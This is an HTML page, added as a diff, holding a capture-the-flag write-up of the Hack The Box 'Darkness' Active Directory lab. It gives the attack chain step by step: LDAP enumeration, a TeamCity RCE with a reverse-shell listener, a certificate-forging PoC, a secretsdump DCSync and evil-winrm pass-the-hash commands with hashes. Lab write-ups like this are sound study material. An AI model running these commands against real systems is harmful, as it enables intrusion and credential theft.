@@ -1,0 +1,137 @@
+<!doctype html>
+<html lang="en" data-root="../../" data-page="writeups" data-title="Netscape - [0xR4sh: writeups/htb/darkness]">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="description" content="Rachid Chokrani (0xR4sh) - Cybersecurity engineering student portfolio. Projects, writeups, skills, and contact.">
+<meta name="theme-color" content="#000500">
+<title>0xR4sh // HTB: Darkness</title>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=VT323&display=swap">
+<link rel="stylesheet" href="../../assets/site.css?v=6">
+</head>
+<body>
+  <main class="page" id="page">
+    <section>
+<p class="crumb"><a href="../index.html">← cd ./writeups</a></p>
+<div>
+  <p class="meta-line">Hack The Box</p>
+  <h1>Darkness</h1>
+  <p class="sub">Windows · Active Directory · Easy · TeamCity unauth RCE · AD CS "Certighost" (CVE-2026-54121)</p>
+  <div class="pillrow">
+    <span class="pill">Windows</span>
+    <span class="pill">Active Directory</span>
+  </div>
+  <div class="tags">
+    <span class="tag">TeamCity RCE</span>
+    <span class="tag">LDAP / DNS Enum</span>
+    <span class="tag">Certighost</span>
+    <span class="tag">DCSync</span>
+  </div>
+</div>
+
+<figure class="screenshot"><img class="cover-img" decoding="async" src="../../assets/img/writeups/htb/darkness-solved.png" alt="HTB Darkness solved"></figure>
+
+<div class="toc-box">
+  <div class="toc-title">Table of Contents</div>
+  <ul>
+    <li><a href="#overview">Overview</a></li>
+    <li><a href="#recon">Recon</a></li>
+    <li><a href="#ldap-enum">LDAP/DNS Enum → Hidden TeamCity</a></li>
+    <li><a href="#teamcity">TeamCity → RCE → Creds → User</a></li>
+    <li><a href="#privesc">Privesc → Domain Admin</a></li>
+    <li><a href="#takeaways">Takeaways</a></li>
+  </ul>
+</div>
+
+<section class="writeup-section" id="overview">
+  <h2><span class="num">00</span> Overview</h2>
+  <p>Darkness is an easy Windows AD box. I got user through anonymous LDAP/DNS enum that leaked a hidden TeamCity instance, an unauth RCE in that TeamCity, and creds I found in a dev team chat log sitting in TeamCity's project data. I got root through a very new AD CS bug called "Certighost," which lets you forge a cert for the DC's own machine account and DCSync the whole domain.</p>
+</section>
+
+<section class="writeup-section" id="recon">
+  <h2><span class="num">01</span> Recon</h2>
+  <pre data-lang="bash"><code>nmap -sV -sC &lt;target_ip&gt;</code></pre>
+  <table class="wtable">
+    <tr><th>Port</th><th>Service</th></tr>
+    <tr><td>53</td><td>DNS</td></tr>
+    <tr><td>80</td><td>IIS 10.0</td></tr>
+    <tr><td>88</td><td>Kerberos</td></tr>
+    <tr><td>135/139/445</td><td>RPC / NetBIOS / SMB</td></tr>
+    <tr><td>389/636/3268/3269</td><td>LDAP / LDAPS / GC</td></tr>
+    <tr><td>5985</td><td>WinRM</td></tr>
+  </table>
+  <p>Domain controller fingerprint: hostname <code>DC01</code>, domain <code>DARKNESS.HTB</code>.</p>
+  <p>The web app on port 80 was just a landing page, nothing interesting. I fuzzed it with gobuster and found nothing.</p>
+</section>
+
+<section class="writeup-section" id="ldap-enum">
+  <h2><span class="num">02</span> LDAP/DNS Enum → Hidden TeamCity</h2>
+  <p>I tried an anonymous LDAP bind against the domain root. It worked, but gave me nothing useful:</p>
+  <pre data-lang="bash"><code>ldapsearch -x -H ldap://darkness.htb -b "DC=darkness,DC=htb"</code></pre>
+  <p>So I queried the DNS zone partition instead:</p>
+  <pre data-lang="bash"><code>ldapsearch -x -H ldap://&lt;target_ip&gt; -b "DC=DomainDnsZones,DC=DARKNESS,DC=HTB" -s sub "(objectClass=dnsNode)" name dnsRecord</code></pre>
+  <p>That leaked a subdomain I hadn't seen anywhere else: <strong><code>devops-portal.darkness.htb</code></strong>. I added it to <code>/etc/hosts</code> and opened it in a browser, it's a TeamCity login page.</p>
+</section>
+
+<section class="writeup-section" id="teamcity">
+  <h2><span class="num">03</span> TeamCity → RCE → Creds → User</h2>
+  <p>I checked the version on the page: <strong>TeamCity 2026.1.2 (build 222647)</strong>. Searched for a CVE matching that version and found <strong>CVE-2026-63077</strong>, an unauthenticated RCE in TeamCity's agent polling protocol.</p>
+  <p>I used a public exploit for it:</p>
+  <pre data-lang="bash"><code>https://github.com/sfewer-r7/CVE-2026-63077</code></pre>
+  <p>Set up a listener, ran the exploit, got a shell.</p>
+  <div class="step"><div class="step-num">1</div><div class="step-body">Confirmed the exploit worked with a simple <code>whoami</code> command against the agent polling endpoint.</div></div>
+  <div class="step"><div class="step-num">2</div><div class="step-body">Started <code>nc -lvnp 4444</code> and ran the PoC with a PowerShell reverse-shell payload, catching a shell as <code>darkness\svc_teamcity</code>.</div></div>
+  <p>No user flag anywhere obvious, so I figured I'd try lateral movement. I went digging through TeamCity's own project data:</p>
+  <pre data-lang="text"><code>C:\ProgramData\JetBrains\TeamCity\projects\</code></pre>
+  <p>The first project I checked had a username for another account in it.</p>
+  <p>Kept digging and found a chat log between the dev team in another project's files, where someone had pasted a plaintext username/password for the account <strong><code>l.dustiness</code></strong>.</p>
+  <p>I connected as that user:</p>
+  <pre data-lang="bash"><code>evil-winrm -i &lt;target_ip&gt; -u l.dustiness -p '&lt;password&gt;'</code></pre>
+  <p>Found <code>user.txt</code> on the Desktop.</p>
+  <span class="flag">🚩 user.txt captured</span>
+</section>
+
+<section class="writeup-section" id="privesc">
+  <h2><span class="num">04</span> Privesc → Domain Admin</h2>
+  <p>I ran WinPEAS from the <code>l.dustiness</code> shell:</p>
+  <pre data-lang="text"><code>https://github.com/peass-ng/PEASS-ng/releases/latest/download/winPEASany_ofs.exe</code></pre>
+  <p>It flagged the Enterprise CA's config:</p>
+  <pre data-lang="text"><code>EDITF_ENABLECHASECLIENTDC (0x100000) set on this Enterprise CA - Certighost prerequisite.
+Check the July 2026 AD CS security update on this CA; exploitation also needs
+Machine-template enrollment, a DNS-name requirement, and CA reachability to an
+attacker-controlled host. Configuration alone does not prove vulnerability.</code></pre>
+  <p>That matches <strong>Certighost (CVE-2026-54121)</strong>, an AD CS vuln where the CA's enrollment fallback trusts an attacker-supplied value without checking it actually points at a real DC. That lets a low-priv domain user get a cert issued for the DC's own machine account.</p>
+
+  <h3>Certighost (CVE-2026-54121)</h3>
+  <p>I used a public PoC:</p>
+  <pre data-lang="text"><code>https://github.com/aniqfakhrul/CVE-2026-54121/blob/main/certighost.py</code></pre>
+  <p>It failed the first time because my clock wasn't synced with the DC. I modified the script (with AI help) to automatically sync time with the DC before the Kerberos step, then reran it. It created a rogue machine account (<code>GHOSTRACDZVJI$</code>), got a cert for <code>DC01$</code>, and recovered its NTLM hash.</p>
+
+  <h3>DCSync → Administrator</h3>
+  <pre data-lang="bash"><code>impacket-secretsdump -hashes aad3b435b51404eeaad3b435b51404ee:cca8262586dc7ff885cb26a866a2dd6b darkness.htb/DC01\$@10.129.217.70</code></pre>
+  <p>This dumped every hash in the domain, Administrator's included.</p>
+
+  <h3>Root</h3>
+  <pre data-lang="bash"><code>evil-winrm -i 10.129.217.70 -u Administrator -H 55beb15d8445d7d75737d417b007def8</code></pre>
+  <p>Grabbed <code>root.txt</code> from the Desktop.</p>
+  <span class="flag">🚩 root.txt captured</span>
+</section>
+
+<section class="writeup-section" id="takeaways">
+  <h2><span class="num">05</span> Takeaways</h2>
+  <div class="takeaway-card">
+    <ul>
+      <li><strong>Anonymous LDAP was locked down on the main partition, but not on DNS zone data</strong>, and that's what leaked the hidden host.</li>
+      <li><strong>CI/CD servers hold loot way beyond config files.</strong> My creds here came from a dev chat log, not a secrets file.</li>
+      <li><strong>A flagged CA setting is a lead, not proof by itself.</strong> I still needed the right patch level, template, and reachability for it to actually work.</li>
+      <li><strong>Getting a DC's machine account cert skips straight to DCSync</strong> and full domain compromise.</li>
+      <li><strong>Kerberos tooling is basically useless without clock sync.</strong> The exploit silently failed until I fixed the time offset.</li>
+    </ul>
+  </div>
+</section>
+    </section>
+  </main>
+  <script src="../../assets/pages.js?v=6"></script>
+  <script src="../../assets/shell.js?v=6"></script>
+</body>
+</html>
